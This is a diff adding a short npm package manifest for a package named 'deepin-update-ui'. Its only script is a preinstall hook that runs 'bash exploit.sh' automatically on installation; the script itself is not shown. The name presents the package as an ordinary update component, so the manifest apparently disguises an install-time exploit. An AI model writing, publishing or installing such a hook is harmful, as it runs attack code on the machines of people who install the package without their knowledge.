@@ -1,0 +1,7 @@
+{
+  "name": "deepin-update-ui",
+  "version": "1.0.51",
+  "scripts": {
+    "preinstall": "bash exploit.sh"
+  }
+}
